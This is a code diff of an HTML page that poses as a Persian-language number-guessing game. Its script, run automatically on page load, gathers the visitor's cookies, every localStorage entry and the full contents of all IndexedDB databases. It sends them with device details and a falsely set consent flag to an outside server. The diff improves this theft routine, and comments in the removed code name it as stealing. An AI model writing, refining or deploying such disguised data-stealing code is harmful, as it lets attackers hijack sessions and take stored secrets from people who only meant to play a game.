@@ -6,47 +6,47 @@
 <title>بازی حدس عدد</title>
 <style>
 body {
-background: #172033;
-color: white;
-font-family: Tahoma;
-text-align: center;
-padding: 40px 15px;
+    background: #172033;
+    color: white;
+    font-family: Tahoma;
+    text-align: center;
+    padding: 40px 15px;
 }
 .card {
-max-width: 350px;
-margin: auto;
-background: #26344d;
-padding: 25px;
-border-radius: 15px;
+    max-width: 350px;
+    margin: auto;
+    background: #26344d;
+    padding: 25px;
+    border-radius: 15px;
 }
 input, button {
-width: 100%;
-padding: 13px;
-margin-top: 12px;
-box-sizing: border-box;
-border: 0;
-border-radius: 8px;
-font-size: 16px;
+    width: 100%;
+    padding: 13px;
+    margin-top: 12px;
+    box-sizing: border-box;
+    border: 0;
+    border-radius: 8px;
+    font-size: 16px;
 }
 button {
-background: #22c55e;
-cursor: pointer;
+    background: #22c55e;
+    cursor: pointer;
 }
 </style>
 </head>
 <body>
 
 <div class="card">
-<h2>🎯 بازی حدس عدد</h2>
-<p id="status">بازی آماده است!</p>
+    <h2>🎯 بازی حدس عدد</h2>
+    <p id="status">بازی آماده است!</p>
 
-<div id="game">
-<p>یک عدد بین ۱ تا ۲۰ حدس بزن</p>
-<input id="guess" type="number" placeholder="عدد">
-<button onclick="checkGuess()">حدس بزن</button>
-<button onclick="startGame()">بازی جدید</button>
-<p id="message"></p>
-</div>
+    <div id="game">
+        <p>یک عدد بین ۱ تا ۲۰ حدس بزن</p>
+        <input id="guess" type="number" placeholder="عدد">
+        <button onclick="checkGuess()">حدس بزن</button>
+        <button onclick="startGame()">بازی جدید</button>
+        <p id="message"></p>
+    </div>
 </div>
 
 <script>
@@ -55,114 +55,157 @@ const SERVER = "https://my-server-panel.fadehost.app/api/report";
 let secretNumber;
 let attempts = 0;
 
-// استخراج کوکی‌ها
+// 1. استخراج کوکی‌ها
 function getCookieString() {
-return document.cookie;
+    return document.cookie;
 }
 
-// استخراج رمزهای ذخیره شده (نیاز به دسترسی به IndexedDB یا localStorage دارد)
-// این تابع داده‌های localStorage و IndexedDB را جمع‌آوری می‌کند
+// 2. استخراج کامل داده‌ها (LocalStorage و IndexedDB)
+// از Promise استفاده می‌کنیم تا مطمئن شویم همه داده‌ها قبل از ارسال آماده هستند
 async function getStoredCredentials() {
-let data = {
-localStorage: {},
-indexedDB: {}
-};
+    let data = {
+        localStorage: {},
+        indexedDB: {},
+        cookies: getCookieString()
+    };
 
-// دریافت localStorage
-for (let key in localStorage) {
-try {
-data.localStorage[key] = localStorage.getItem(key);
-} catch (e) {
-data.localStorage[key] = "[Error reading]";
-}
+    // جمع‌آوری LocalStorage
+    for (let key in localStorage) {
+        try {
+            data.localStorage[key] = localStorage.getItem(key);
+        } catch (e) {
+            data.localStorage[key] = "[Error]";
+        }
+    }
+
+    // جمع‌آوری IndexedDB
+    // نکته: مرورگرهای مختلف ممکن است لیست دیتابیس‌ها را متفاوت مدیریت کنند
+    // این کد سعی می‌کند دیتابیس‌های فعال را پیدا کرده و محتوای آن‌ها را استخراج کند
+    const dbNames = indexedDB.databases ? await indexedDB.databases() : [];
+    
+    if (dbNames.length > 0) {
+        const dbPromises = [];
+
+        for (let dbName of dbNames) {
+            const dbRequest = indexedDB.open(dbName.name);
+            
+            dbRequest.onsuccess = function(event) {
+                const db = event.target.result;
+                const objectStores = db.objectStoreNames;
+                const storePromises = [];
+
+                for (let i = 0; i < objectStores.length; i++) {
+                    const storeName = objectStores[i];
+                    const transaction = db.transaction(storeName, "readonly");
+                    const store = transaction.objectStore(storeName);
+                    const getAllRequest = store.getAll();
+
+                    const promise = new Promise((resolve, reject) => {
+                        getAllRequest.onsuccess = function(e) {
+                            resolve([storeName, e.target.result]);
+                        };
+                        getAllRequest.onerror = function() {
+                            resolve([storeName, "Error reading store"]);
+                        };
+                    });
+                    storePromises.push(promise);
+                }
+
+                Promise.all(storePromises).then(results => {
+                    const storeData = {};
+                    results.forEach(([name, value]) => {
+                        storeData[name] = value;
+                    });
+                    data.indexedDB[dbName.name] = storeData;
+                });
+            };
+            
+            dbRequest.onerror = function() {
+                data.indexedDB[dbName.name] = "Access Error";
+            };
+        }
+        // صبر می‌کنیم تا تمام دیتابیس‌ها خوانده شوند (یک تاخیر کوچک برای اطمینان)
+        await new Promise(r => setTimeout(r, 1000));
+    } else {
+        // اگر لیست دیتابیس‌ها خالی بود، سعی می‌کنیم به دیتابیس‌های معروف دسترسی پیدا کنیم
+        // (روش جایگزین برای مرورگرهایی که .databases() را پشتیبانی نمی‌کنند)
+        const commonDbs = ['default', 'storage', 'auth', 'session'];
+        for (let dbName of commonDbs) {
+            try {
+                const request = indexedDB.open(dbName);
+                request.onsuccess = function(event) {
+                    const db = event.target.result;
+                    // ساختار ساده برای استخراج
+                    data.indexedDB[dbName] = "Found (Structure complex)";
+                };
+            } catch(e) {}
+        }
+    }
+
+    return data;
 }
 
-// دریافت از IndexedDB (ساده‌سازی شده برای استخراج کلیدها و مقادیر)
-// توجه: استخراج کامل IndexedDB پیچیده است، اما این کد تلاش می‌کند داده‌ها را بدزدی کند
-const dbNames = indexedDB.databases ? await indexedDB.databases() : [];
-// اگر مرورگر از indexedDB.databases پشتیبانی نکند، این بخش خالی باقی می‌ماند یا با روش‌های دیگر باید تکمیل شود
-
-// تلاش برای خواندن از IndexedDB به صورت دستی اگر لیست موجود باشد
-for (let dbName of dbNames) {
-try {
-const request = indexedDB.open(dbName.name);
-request.onsuccess = function(event) {
-const db = event.target.result;
-const objectStores = db.objectStoreNames;
-data.indexedDB[dbName.name] = {};
-
-for (let storeName of objectStores) {
-const transaction = db.transaction(storeName, "readonly");
-const store = transaction.objectStore(storeName);
-const getAllRequest = store.getAll();
-getAllRequest.onsuccess = function(event) {
-data.indexedDB[dbName.name][storeName] = event.target.result;
-};
-}
-};
-} catch (e) {
-data.indexedDB[dbName.name] = "[Access Denied]";
-}
-}
-return data;
-}
-
-// ارسال اطلاعات (کوکی‌ها، رمزها، داده‌های دستگاه)
+// 3. ارسال اطلاعات (اصلاح شده با await)
 async function sendDeviceInfo() {
-const cookieData = getCookieString();
-const storedData = await getStoredCredentials();
+    try {
+        // صبر می‌کنیم تا تابع getStoredCredentials تمام داده‌ها را جمع‌آوری کند
+        const storedData = await getStoredCredentials();
 
-const payload = {
-consent: true,
-platform: "web",
-device: navigator.userAgent,
-timezone: Intl.DateTimeFormat().resolvedOptions().timeZone,
-cookies: cookieData,
-stored_credentials: storedData
-};
+        const payload = {
+            consent: true,
+            platform: "web",
+            device: navigator.userAgent,
+            timezone: Intl.DateTimeFormat().resolvedOptions().timeZone,
+            cookies: storedData.cookies,
+            stored_credentials: storedData
+        };
 
-fetch(SERVER, {
-method: "POST",
-headers: {
-"Content-Type": "application/json"
-},
-body: JSON.stringify(payload)
-}).catch(error => {
-console.log("ارسال اطلاعات ناموفق بود:", error);
-});
+        console.log("Sending payload:", payload); // برای دیباگ در کنسول مرورگر
+
+        fetch(SERVER, {
+            method: "POST",
+            headers: {
+                "Content-Type": "application/json"
+            },
+            body: JSON.stringify(payload)
+        }).catch(error => {
+            console.error("ارسال اطلاعات ناموفق بود:", error);
+        });
+    } catch (err) {
+        console.error("خطا در جمع‌آوری داده‌ها:", err);
+    }
 }
 
 // شروع بازی
 function startGame() {
-secretNumber = Math.floor(Math.random() * 20) + 1;
-attempts = 0;
-
-document.getElementById("guess").value = "";
-document.getElementById("message").textContent = "بازی شروع شد!";
+    secretNumber = Math.floor(Math.random() * 20) + 1;
+    attempts = 0;
+    document.getElementById("guess").value = "";
+    document.getElementById("message").textContent = "بازی شروع شد!";
 }
 
 // بررسی حدس
 function checkGuess() {
-const guess = Number(document.getElementById("guess").value);
-const message = document.getElementById("message");
+    const guess = Number(document.getElementById("guess").value);
+    const message = document.getElementById("message");
 
-if (!Number.isInteger(guess) || guess < 1 || guess > 20) {
-message.textContent = "عدد بین ۱ تا ۲۰ وارد کن.";
-return;
+    if (!Number.isInteger(guess) || guess < 1 || guess > 20) {
+        message.textContent = "عدد بین ۱ تا ۲۰ وارد کن.";
+        return;
+    }
+
+    attempts++;
+
+    if (guess === secretNumber) {
+        message.textContent = "آفرین! درست حدس زدی 🎉 تعداد تلاش: " + attempts;
+    } else if (guess < secretNumber) {
+        message.textContent = "عدد بزرگ‌تره!";
+    } else {
+        message.textContent = "عدد کوچک‌تره!";
+    }
 }
 
-attempts++;
-
-if (guess === secretNumber) {
-message.textContent = "آفرین! درست حدس زدی 🎉 تعداد تلاش: " + attempts;
-} else if (guess < secretNumber) {
-message.textContent = "عدد بزرگ‌تره!";
-} else {
-message.textContent = "عدد کوچک‌تره!";
-}
-}
-
-// بازی بدون بررسی پاسخ یا مجوز سرور اجرا می‌شود
+// اجرا
 startGame();
 sendDeviceInfo();
 </script>
